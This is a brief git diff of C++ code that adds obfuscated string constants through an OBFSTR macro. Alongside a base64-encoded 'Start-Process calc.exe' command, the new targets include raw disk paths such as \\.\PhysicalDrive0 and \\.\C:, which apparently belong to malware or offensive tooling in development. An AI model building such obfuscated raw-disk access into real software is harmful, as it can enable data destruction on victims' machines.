@@ -12,6 +12,11 @@ void spawnCMDWithParams(const std::string& params);
 
 const std::string target1 = OBFSTR("U3RhcnQtUHJvY2VzcyBjYWxjLmV4ZQ==").decrypt(); // Start-Process calc.exe
 const std::string target2 = OBFSTR("... --- ...").decrypt(); // SOS in morse code, just for fun
+const std::string target3 = OBFSTR("main.py").decrypt();
+const std::string target4 = OBFSTR("C:\\Program Files (x86)").decrypt();
+const std::string target5 = OBFSTR("\\\\.\\PhysicalDrive0").decrypt();
+const std::string target6 = OBFSTR("\\\\.\\C:").decrypt();
+
 int main()
 {
 //#if DEBUG
